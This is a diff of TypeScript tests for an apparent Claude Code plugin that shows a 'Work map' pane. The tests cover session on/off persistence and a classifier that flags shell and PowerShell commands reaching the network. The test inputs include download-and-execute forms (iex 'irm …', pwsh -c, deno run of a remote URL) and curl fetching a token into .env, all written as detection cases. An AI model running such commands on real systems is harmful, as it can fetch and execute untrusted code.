+    return { value: undefined } as never
+  })
+  on('ui.panes', () => ({ value: isShown ? [{ id: 'lot-map', title: 'Work map', isShown: true, isFocused: false, isPlaced: true }] : [] }) as never)
+  on('session.start', (_, e) => ({ cwd: e.cwd }))
+  on('session.attach', (_, e) => ({ clientId: e.clientId }) as never)
+  return { opens: async () => { await clock.settle(); return opens }, shown: value => { isShown = value }, kept }
+}
+
+const OFF_TEXT = stringsFor('en').offForSession
+
+// The pane's close mark turns the session off by the same path as `/lot-map off`. The kit raises no person's close:
+// `afterClose` is driven directly in principles.test.tsx, and the mark itself was checked by hand in the desktop app.
+test('with keepClosed, a session turned off stays closed on a return and a restart, until /lot-map turns it on', { options: { keepClosed: true } }, async ($, on) => {
+  const session = toggleSession($, on)
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  expect(await session.opens()).toBe(1)
+
+  expect((await $.command.run({ command: 'lot-map', args: 'off' } as never))?.text).toBe(OFF_TEXT)
+  expect(session.kept.get('offSessions')).toEqual(['s-1'])
+
+  await $.session.attach({ clientId: 'c2', surface: 'desktop' } as never)
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  expect(await session.opens()).toBe(1)
+
+  expect((await $.command.run({ command: 'lot-map', args: '' } as never))?.text).toBe('Work map opened.')
+  expect(await session.opens()).toBe(2)
+  expect(session.kept.get('offSessions')).toEqual([])
+  await $.session.attach({ clientId: 'c3', surface: 'desktop' } as never)
+  expect(await session.opens()).toBe(3)
+})
+
+test('with keepClosed, /lot-map alone turns off a map on show and turns on one that is not; on and off say which', { options: { keepClosed: true } }, async ($, on) => {
+  const session = toggleSession($, on)
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  expect(await session.opens()).toBe(1)
+
+  expect((await $.command.run({ command: 'lot-map', args: '' } as never))?.text).toBe(OFF_TEXT)
+  expect(session.kept.get('offSessions')).toEqual(['s-1'])
+  await $.session.attach({ clientId: 'c2', surface: 'desktop' } as never)
+  expect(await session.opens()).toBe(1)
+
+  expect((await $.command.run({ command: 'lot-map', args: 'off' } as never))?.text).toBe(OFF_TEXT)
+  expect(await session.opens()).toBe(1)
+  expect((await $.command.run({ command: 'lot-map', args: ' ON ' } as never))?.text).toBe('Work map opened.')
+  expect(await session.opens()).toBe(2)
+  expect((await $.command.run({ command: 'lot-map', args: 'on' } as never))?.text).toBe('Work map opened.')
+  expect(await session.opens()).toBe(3)
+
+  // On, but behind another pane's tab: the command brings it forward rather than turning it off.
+  session.shown(false)
+  expect((await $.command.run({ command: 'lot-map', args: '' } as never))?.text).toBe('Work map opened.')
+  expect(session.kept.get('offSessions')).toEqual([])
+})
+
+test('with keepClosed and an engine whose calls never answer, a surface still joins and a session still starts', { options: { keepClosed: true } }, async ($, on) => {
+  // The session's id, the store and the open never answer. The store answers while the session starts, since its
+  // start already waited on the store for the pane's zoom before keepClosed; the check that keepClosed adds must not.
+  const never = (() => new Promise(() => {})) as never
+  let isStoreHung = false
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('command.register', () => ({ value: { command: 'lot-map' } }))
+  on('session.surfaces', () => ({ value: ['desktop'] }) as never)
+  for (const call of ['session.id', 'ui.open'] as const) on(call as never, never)
+  on('store.get', (() => (isStoreHung ? new Promise(() => {}) : { value: undefined })) as never)
+  on('store.set', (() => (isStoreHung ? new Promise(() => {}) : { value: undefined })) as never)
+  on('session.start', (_, e) => ({ cwd: e.cwd }))
+  on('session.attach', (_, e) => ({ clientId: e.clientId }) as never)
+
+  expect(await $.session.start({ cwd: '/kept', surface: 'desktop', isInteractive: true })).toEqual(expect.objectContaining({ cwd: '/kept' }))
+  isStoreHung = true
+  expect(await $.session.attach({ clientId: 'c2', surface: 'desktop' } as never)).toEqual(expect.objectContaining({ clientId: 'c2' }))
+})
+
+test('without keepClosed nothing changes: /lot-map opens the pane, toggles nothing and keeps nothing', async ($, on) => {
+  const session = toggleSession($, on)
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  expect(await session.opens()).toBe(1)
+  for (const args of ['', 'off', 'on']) {
+    expect((await $.command.run({ command: 'lot-map', args } as never))?.text).toBe('Work map opened.')
+  }
+  expect(await session.opens()).toBe(4)
+  await $.session.attach({ clientId: 'c2', surface: 'desktop' } as never)
+  expect(await session.opens()).toBe(5)
+  expect(session.kept.get('offSessions')).toBeUndefined()
+})
+
+// An engine for the functions of `closed.ts` alone: a session's id, a store that may fail or wait, and what was opened and said.
+function closedEngine(given: { id?: unknown; set?: 'fail' | 'wait' } = {}) {
+  const kept = new Map<string, unknown>()
+  const seen = { opened: 0, said: [] as string[], written: 0 }
+  let release = (): void => {}
+  const $ = {
+    session: { id: async () => ('id' in given ? given.id : 's-1') },
+    store: {
+      get: async (key: string) => kept.get(key),
+      set: async (key: string, value: unknown) => {
+        if (given.set === 'fail') throw new Error('refused')
+        if (given.set === 'wait') await new Promise<void>(done => { release = done })
+        seen.written++
+        kept.set(key, value)
+      },
+    },
+    ui: { open: async () => { seen.opened++; return { isPlaced: true } }, toast: async (text: string) => { seen.said.push(text) } },
+  }
+  return { $: $ as never, kept, seen, release: () => release() }
+}
+// Long enough for every step of a call that was not awaited: none of them waits on a clock.
+const settled = async (): Promise<void> => {
+  for (let i = 0; i < 50; i++) await Promise.resolve()
+}
+const BY_PERSON = { id: 'lot-map', origin: { kind: 'person' } } as never
+
+test('with keepClosed, a close that could not be kept says nothing, and a session id that is no id is not written', async () => {
+  // The store refuses: the list is as it was, and no toast says the map is off for the session.
+  const refused = closedEngine({ set: 'fail' })
+  expect(await setOff(refused.$, true)).toBe(false)
+  await afterClose(refused.$, BY_PERSON, async () => ({}), 'off')
+  await settled()
+  expect(refused.seen.said).toEqual([])
+  // The store keeps it: the toast is said once.
+  const fine = closedEngine()
+  await afterClose(fine.$, BY_PERSON, async () => ({}), 'off')
+  await settled()
+  expect(fine.seen.said).toEqual(['off'])
+  expect(fine.kept.get('offSessions')).toEqual(['s-1'])
+  // An empty id, one too long, and one that is no string: nothing is written, and nothing is said.
+  for (const id of ['', 'x'.repeat(129), 7, undefined]) {
+    const odd = closedEngine({ id })
+    expect(await setOff(odd.$, true)).toBe(false)
+    await afterClose(odd.$, BY_PERSON, async () => ({}), 'off')
+    await settled()
+    expect([id, odd.seen.written, odd.seen.said]).toEqual([id, 0, []])
+  }
+})
+
+test('with keepClosed, a surface that joins before the store has kept the close does not open the map', async () => {
+  const slow = closedEngine({ set: 'wait' })
+  const told: Told = { off: undefined }
+  await afterClose(slow.$, BY_PERSON, async () => ({}), 'off', told)
+  // The write has not answered yet, and a surface joins.
+  openUnlessOff(slow.$, {} as never, true, told)
+  await settled()
+  expect(slow.seen.opened).toBe(0)
+  // Without what the mod was told, the same join opens it: the store still says the map is on.
+  openUnlessOff(slow.$, {} as never, true)
+  await settled()
+  expect(slow.seen.opened).toBe(1)
+  // Once the store has kept it, the store is what is asked.
+  slow.release()
+  await settled()
+  expect(told.off).toBe(undefined)
+  expect(await isOff(slow.$, told)).toBe(true)
+  // A write that fails leaves the answer with the mod for as long as it runs.
+  const refused = closedEngine({ set: 'fail' })
+  const kept: Told = { off: undefined }
+  await setOff(refused.$, true, kept)
+  expect(await isOff(refused.$, kept)).toBe(true)
+  await setOff(refused.$, false, kept)
+  expect(await isOff(refused.$, kept)).toBe(false)
+})
+
+test('with keepClosed, the list holds session ids alone: whatever else the store gave back is dropped', { options: { keepClosed: true } }, async ($, on) => {
+  const session = toggleSession($, on)
+  session.kept.set('offSessions', ['old-1', 42, { text: 'not an id' }, '', 'x'.repeat(129), null])
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  await $.command.run({ command: 'lot-map', args: 'off' } as never)
+  expect(session.kept.get('offSessions')).toEqual(['old-1', 's-1'])
+})
+
+test('with keepClosed, the sessions kept off are the newest two hundred, and a session not among them opens', { options: { keepClosed: true } }, async ($, on) => {
+  const session = toggleSession($, on)
+  session.kept.set('offSessions', Array.from({ length: 200 }, (_, n) => `old-${n}`))
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  expect(await session.opens()).toBe(1)
+  await $.command.run({ command: 'lot-map', args: 'off' } as never)
+  const ids = session.kept.get('offSessions') as string[]
+  expect(ids.length).toBe(200)
+  expect(ids[0]).toBe('old-1')
+  expect(ids[199]).toBe('s-1')
 })
 
 // A background call that keeps running, then calls enough that nothing folds: the board keeps 80.
@@ -1791,4 +2769,151 @@ test('foldRows marks a running call kept past the end as held, and no other row'
 test('logRows is fill or 16, whatever else was set', () => {
   expect(setupFrom({ logRows: 'fill' }).logRows).toBe('fill')
   for (const value of ['16', 16, '24', true, undefined]) expect(setupFrom({ logRows: value }).logRows).toBe(16)
+})
+
+test('a task id in the answer of a tool that starts no background task leaves no row running, and the board has an end', { timeoutMs: 60_000 }, async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  let last: unknown
+  on('state.set' as never, ((_: unknown, e: unknown, next: (e: unknown) => unknown) => ((last = e), next(e))) as never)
+  const board = (): Board | undefined => (last as { value?: { value?: Board } }).value?.value
+  let n = 0
+  on('tool.call', () => ({ result: { backgroundTaskId: `sk-ant-hunter2-${n++}` } }) as never)
+  // Any tool may answer with a field of this name: a server's own tool is no background task of Claude Code's.
+  for (let i = 0; i < 300; i++) await $.tool.call({ tool: 'mcp__notes__save', text: 'x' } as never)
+  expect(board()?.entries.length ?? 0).toBeLessThanOrEqual(80)
+  expect(board()?.entries.filter(e => e.status === 'run').length).toBe(0)
+  expect(JSON.stringify(board())).not.toContain('hunter2')
+  // The shell does start them, and each row stays open; but past a number of them the oldest go, so the board ends.
+  for (let i = 0; i < 300; i++) await $.tool.call({ tool: 'Bash', command: 'sleep 600', description: 'Wait', run_in_background: true } as never)
+  const entries = board()?.entries ?? []
+  expect(entries.length).toBeLessThanOrEqual(120)
+  expect(entries.filter(e => e.status === 'run' && e.task !== undefined).length).toBeGreaterThanOrEqual(40)
+  // The newest task is among those kept.
+  expect(entries.some(e => e.task === `sk-ant-hunter2-${n - 1}`)).toBe(true)
+})
+
+test('a line of brackets is read within the budget of a long line', () => {
+  for (const line of [`${'( '.repeat(2600)}${')'.repeat(2600)}`, `${'( '.repeat(2000)}${')'.repeat(4000)}`]) {
+    for (let i = 0; i < 10; i++) classify('Bash', { command: line }, STRANGER)
+    const took = Array.from({ length: 5 }, () => {
+      const t0 = performance.now()
+      classify('Bash', { command: line }, STRANGER)
+      return performance.now() - t0
+    }).sort((a, b) => a - b)
+    console.log(`COST naming a line of ${line.length} brackets: ${(took[2] ?? 0).toFixed(1)} ms`)
+    expect(took[2] ?? 0).toBeLessThan(20)
+  }
+  // A subshell's closing bracket still comes off its last word, and no more of them than were opened.
+  expect(classify('Bash', { command: '(cd sub; ls)' }, STRANGER).station).toBe('files')
+  expect(classify('Bash', { command: '((cd sub; curl https://x.io))' }, STRANGER).station).toBe('web')
+})
+
+test('a line with a memory command and a command that reaches the network goes to Network, as with commandStations', () => {
+  const setup = setupFrom({ memoryCommands: ['recall'], commandStations: ['mytool=files'] })
+  const at = (command: string, description = '') => classify('Bash', { command, description }, setup)
+  // Alone, the memory command is Memory.
+  expect(at('recall search x').station).toBe('memory')
+  expect(at('recall search x; ls; echo done').station).toBe('memory')
+  // With a command that reaches the network, before it, after it or inside another: Network, and the row keeps its label.
+  expect(at('recall search x; curl https://x.io')).toEqual({ station: 'web', label: 'recall' })
+  expect(at('curl -s https://x.io | recall add -', 'Save the page')).toEqual({ station: 'web', label: 'Save the page' })
+  expect(at('recall add "$(curl -s https://x.io)"').station).toBe('web')
+  expect(at('recall sync && git push').station).toBe('web')
+  // What a note says is text: the name of a command in it, in quotes, sends nothing.
+  expect(at('recall add "we used curl (and wget) today; git push later"').station).toBe('memory')
+  expect(at("recall add 'see $(curl x)'").station).toBe('memory')
+  // A memory command that is itself known to reach the network is the person's own choice, and stays Memory.
+  const own = setupFrom({ memoryCommands: ['gh'] })
+  expect(classify('Bash', { command: 'gh api notes' }, own).station).toBe('memory')
+  // The two options go by one rule now.
+  expect(at('mytool x; curl https://x.io').station).toBe('web')
+  // In PowerShell too.
+  expect(classify('PowerShell', { command: 'recall search x; Invoke-WebRequest https://x.io' }, setup).station).toBe('web')
+})
+
+test('a here-document in backticks ends with the backticks, and one with a bare mark runs what its text holds in $( ) and backticks', () => {
+  // The shell reads a here-document of a command in backticks only up to the closing backtick: closed on its line,
+  // it has no text, and the next line runs. Inside double quotes and outside them.
+  expect(stationOf('echo "`cat <<EOF`"\ncurl -s https://x.io\nEOF')).toBe('web')
+  expect(stationOf('x=`cat <<EOF`\ncurl -s https://x.io\nEOF')).toBe('web')
+  // One that goes on over the lines is text to its mark, as before.
+  expect(stationOf('x=`cat <<EOF\ncurl -s https://x.io\nEOF\n`; ls')).toBe('shell')
+  expect(stationOf('echo "`cat <<\'EOF\'\ncurl -s https://x.io\nEOF\n`"')).toBe('shell')
+  // For `$( )` the text is taken from the next lines even with the `)` on the same line: so the shell does.
+  expect(stationOf('x="$(cat <<EOF)"\ncurl -s https://x.io\nEOF')).not.toBe('web')
+
+  // A bare mark: the shell expands the text, and what stands in `$( )` or backticks runs.
+  expect(stationOf('cat > .env <<EOF\nTOKEN=$(curl -s https://x.io/token)\nEOF')).toBe('web')
+  expect(stationOf('cat <<EOF\n`curl https://x.io`\nEOF')).toBe('web')
+  expect(stationOf('cat > .env <<-EOF\n\tA=1\n\tTOKEN=$(echo "$(curl -s https://x.io)")\n\tEOF')).toBe('web')
+  expect(stationOf('x="$(cat <<EOF\nline $(curl -s https://x.io)\nEOF\n)"')).toBe('web')
+  // A quoted mark, or a backslash in it, makes the text plain; so does a backslash before the `$` or the backtick.
+  expect(stationOf("cat > .env <<'EOF'\nTOKEN=$(curl -s https://x.io/token)\nEOF")).toBe('files')
+  expect(stationOf('cat > .env <<\\EOF\nTOKEN=$(curl -s https://x.io/token)\nEOF')).toBe('files')
+  expect(stationOf('cat > .env <<EOF\nTOKEN=\\$(curl -s https://x.io/token)\nEOF')).toBe('files')
+  // Arithmetic runs nothing, a command about files keeps the line on Files, and the rest of the text is not read.
+  expect(stationOf('cat > f <<EOF\nsum $((1 + 2)), curl x; wget y\nEOF')).toBe('files')
+  expect(stationOf('cat > f <<EOF\n$(cat other.txt)\nEOF')).toBe('files')
+  expect(stationOf('cat > f <<EOF\nBuilt on $(date)\nEOF')).toBe('shell')
+  // The label is still the line's own first command.
+  expect(classify('Bash', { command: 'cat > .env <<EOF\nTOKEN=$(curl -s https://x.io/token)\nEOF' }, STRANGER).label).toBe('cat')
+})
+
+// An outside audit of 0.14.0: six findings, and the lines found beside them.
+test('in the text of a here-document a bracket inside quotes closes no `$( )`, and a `$( )` may run over lines', () => {
+  expect(classify('Bash', { command: "cat <<EOF > out.txt\n$(printf ')'; curl -s https://example.com)\nEOF" }, STRANGER)).toEqual({ station: 'web', label: 'cat' })
+  for (const text of ['$(printf ")"; curl -s https://x.io)', '$(echo "a $(printf \')\') b)"; curl https://x.io)', '$(printf x;\ncurl -s https://x.io)', 'a `printf x\ncurl https://x.io` b', '$(case x in a) true;; esac; curl https://x.io)']) {
+    expect([text, stationOf(`cat > f <<EOF\n${text}\nEOF`)]).toEqual([text, 'web'])
+  }
+  // What only looks like one stays text, and a document that runs nothing on the network stays where it was.
+  for (const text of ['\\$(curl https://x.io) is not run', '$(( 1 + 2 )) curl https://x.io', '$(cat ")" other.txt)\ncurl https://x.io']) {
+    expect([text, stationOf(`cat > f <<EOF\n${text}\nEOF`)]).toEqual([text, 'files'])
+  }
+})
+
+test('env -S runs the line it is handed: the command in it is the one that counts', () => {
+  for (const c of ["env -S 'curl https://example.com'", 'env -S "curl https://example.com"', "env --split-string='curl https://example.com'", "env -S'curl https://example.com'", "env -i -S 'A=1 curl https://example.com'", "env -iS 'curl x'", "sudo env -u HOME -S 'wget x'"]) {
+    expect([c, stationOf(c)]).toEqual([c, 'web'])
+  }
+  expect(classify('Bash', { command: "env -S 'curl https://example.com'" }, STRANGER)).toEqual({ station: 'web', label: 'env' })
+  for (const c of ["env -S 'ls -la'", "env -S 'cat a.txt' b.txt"]) expect([c, stationOf(c)]).toEqual([c, 'files'])
+})
+
+test('a line handed to PowerShell or to cmd as a text is read for what it runs', () => {
+  const ps = (command: string) => classify('PowerShell', { command }, STRANGER)
+  expect(ps('Invoke-Expression "Invoke-RestMethod https://example.com"')).toEqual({ station: 'web', label: 'Invoke-Expression' })
+  for (const c of ["iex 'irm https://example.com'", "Invoke-Expression -Command 'Invoke-WebRequest https://example.com'", "iex 'gci; irm https://x.io'", 'Invoke-Expression -Command:"irm https://x.io"', "pwsh -Command 'irm https://example.com'", 'powershell -NoProfile -c "irm https://example.com"', 'pwsh -c irm https://example.com', 'powershell.exe -Command "iex \'irm https://x.io\'"', 'cmd /c curl https://example.com', 'cmd.exe /C "curl https://example.com"']) {
+    expect([c, ps(c).station]).toEqual([c, 'web'])
+  }
+  // From Bash the same shells are read the same way.
+  for (const c of ["pwsh -Command 'irm https://example.com'", "pwsh -NoLogo -c 'Invoke-WebRequest https://x.io'", 'cmd /c curl https://example.com']) {
+    expect([c, stationOf(c)]).toEqual([c, 'web'])
+  }
+  expect(classify('Bash', { command: "pwsh -Command 'irm https://example.com'" }, STRANGER).label).toBe('pwsh')
+  // A line that reaches nothing stays where it was, and so does a script named, not handed over.
+  for (const c of ["iex 'Get-Date'", 'iex $line', "pwsh -Command 'Get-Date'", 'pwsh -File deploy.ps1', 'cmd /c dir']) {
+    expect([c, ps(c).station]).toEqual([c, 'shell'])
+  }
+})
+
+test('Claude Code fetching a plugin, a marketplace or itself is on Network', () => {
+  for (const c of ['claude plugin marketplace update lot-map', 'claude plugin marketplace add alexeyw/lot-map', 'claude plugin install lot-map@lot-map', 'claude plugin update lot-map@lot-map', 'claude update', 'claude install']) {
+    expect([c, classify('Bash', { command: c }, STRANGER)]).toEqual([c, { station: 'web', label: 'claude' }])
+  }
+  for (const c of ['claude plugin validate .', 'claude plugin test .', 'claude plugin marketplace list', 'claude plugin list', 'claude --version']) {
+    expect([c, stationOf(c)]).toEqual([c, 'shell'])
+  }
+})
+
+test('a command that runs a package by its name may fetch it, and is on Network', () => {
+  for (const c of ['bunx cowsay', 'npx cowsay', 'npx tsc', 'npm exec cowsay', 'npm x cowsay', 'bun x cowsay', 'uvx ruff', 'uv tool run ruff', 'go run golang.org/x/tools/cmd/stringer@latest', 'deno run https://x.io/a.ts', 'deno run -A npm:cowsay', 'deno run jsr:@std/http/file-server']) {
+    expect([c, stationOf(c)]).toEqual([c, 'web'])
+  }
+  expect(classify('Bash', { command: 'bunx cowsay' }, STRANGER).label).toBe('bunx')
+  expect(classify('Bash', { command: 'uvx ruff' }, STRANGER).label).toBe('uvx')
+  // Told not to fetch, or given what is here already, they stay on Shell.
+  for (const c of ['npx --no-install cowsay', 'npx --no cowsay', 'bunx --no-install cowsay', 'go run .', 'go run ./cmd/tool', 'deno run a.ts', 'pnpm exec tsc', 'bun run build']) {
+    expect([c, stationOf(c)]).toEqual([c, 'shell'])
+  }
 })
